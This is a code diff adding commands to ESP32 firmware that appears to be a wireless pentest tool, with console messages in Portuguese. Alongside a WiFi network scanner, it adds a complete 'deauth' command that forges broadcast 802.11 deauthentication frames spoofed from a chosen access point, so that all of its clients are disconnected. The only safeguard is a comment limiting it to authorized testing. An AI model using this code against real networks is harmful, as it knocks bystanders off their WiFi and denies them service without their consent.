@@ -3,11 +3,98 @@
 #include "core/wifi/wifi_common.h" //to return MAC addr
 #include "esp_netif.h"
 #include "esp_netif_net_stack.h"
+#include "esp_wifi.h"
 #include "modules/wifi/responder.h"
 #include "modules/wifi/sniffer.h"
 #include "modules/wifi/tcp_utils.h"
+#include "modules/wifi/wifi_atks.h"
 #include <globals.h>
 #include <modules/ethernet/ARPScanner.h>
+
+uint32_t scanCallback(cmd *c) {
+  Command cmd(c);
+  (void)cmd;
+  wifi_mode_t prevMode = WiFi.getMode();
+  if (prevMode == WIFI_MODE_NULL)
+    WiFi.mode(WIFI_STA);
+  serialDevice->println("Escaneando redes WiFi...");
+  int n = WiFi.scanNetworks();
+  if (n <= 0) {
+    serialDevice->println("Nenhuma rede encontrada.");
+  } else {
+    serialDevice->printf("%d redes:\n", n);
+    for (int i = 0; i < n; i++) {
+      serialDevice->printf("%2d) %-32s %s ch%-3d %4ddBm %s\n", i + 1,
+                           WiFi.SSID(i).c_str(), WiFi.BSSIDstr(i).c_str(),
+                           WiFi.channel(i), WiFi.RSSI(i),
+                           WiFi.encryptionType(i) == WIFI_AUTH_OPEN ? "OPEN"
+                                                                    : "ENC");
+    }
+  }
+  WiFi.scanDelete();
+  return true;
+}
+
+// Parses "aa:bb:cc:dd:ee:ff" (or without colons) into 6 bytes.
+static bool parseMacStr(const String &s, uint8_t out[6]) {
+  int vals[6];
+  if (sscanf(s.c_str(), "%x:%x:%x:%x:%x:%x", &vals[0], &vals[1], &vals[2],
+             &vals[3], &vals[4], &vals[5]) != 6 &&
+      sscanf(s.c_str(), "%2x%2x%2x%2x%2x%2x", &vals[0], &vals[1], &vals[2],
+             &vals[3], &vals[4], &vals[5]) != 6)
+    return false;
+  for (int i = 0; i < 6; i++) {
+    if (vals[i] < 0 || vals[i] > 0xFF)
+      return false;
+    out[i] = (uint8_t)vals[i];
+  }
+  return true;
+}
+
+// Headless deauth: `deauth <bssid> <channel> [count]`. Broadcasts deauth frames
+// forged from the given AP on the given channel. For authorized testing only.
+uint32_t deauthCallback(cmd *c) {
+  Command cmd(c);
+  uint8_t bssid[6];
+  String bssidStr = cmd.getArgument("bssid").getValue();
+  bssidStr.trim();
+  if (!parseMacStr(bssidStr, bssid)) {
+    serialDevice->println("ERROR: BSSID invalido (use aa:bb:cc:dd:ee:ff)");
+    return false;
+  }
+  int channel = cmd.getArgument("channel").getValue().toInt();
+  if (channel < 1 || channel > 14) {
+    serialDevice->println("ERROR: canal fora de 1-14");
+    return false;
+  }
+  int count = cmd.getArgument("count").getValue().toInt();
+  if (count <= 0 || count > 10000)
+    count = 100;
+
+  // esp_wifi_80211_tx on the AP interface needs WiFi started in an AP mode.
+  wifi_mode_t mode = WiFi.getMode();
+  if (mode != WIFI_MODE_AP && mode != WIFI_MODE_APSTA)
+    WiFi.mode(WIFI_AP);
+
+  esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+  vTaskDelay(20 / portTICK_PERIOD_MS);
+
+  // Build a broadcast deauth frame forged from the target AP.
+  memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+  const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  memcpy(&deauth_frame[4], broadcast, 6); // destination = all clients
+  memcpy(&deauth_frame[10], bssid, 6);    // source = AP
+  memcpy(&deauth_frame[16], bssid, 6);    // BSSID = AP
+
+  serialDevice->printf("Enviando %d deauth no canal %d...\n", count, channel);
+  for (int i = 0; i < count; i++) {
+    esp_wifi_80211_tx(WIFI_IF_AP, deauth_frame, sizeof(deauth_frame_default),
+                      false);
+    vTaskDelay(1 / portTICK_PERIOD_MS);
+  }
+  serialDevice->println("Deauth concluido.");
+  return true;
+}
 
 uint32_t wifiCallback(cmd *c) {
   Command cmd(c);
@@ -146,6 +233,13 @@ void createWifiCommands(SimpleCLI *cli) {
   wifiCmd.addPosArg("pwd", "");
 
 #if !defined(LITE_VERSION)
+
+  Command scanCmd = cli->addCommand("scan", scanCallback);
+
+  Command deauthCmd = cli->addCommand("deauth", deauthCallback);
+  deauthCmd.addPosArg("bssid");
+  deauthCmd.addPosArg("channel");
+  deauthCmd.addPosArg("count", "100");
 
   Command ScanHostsCmd = cli->addCommand("arp", scanHostsCallback);
 
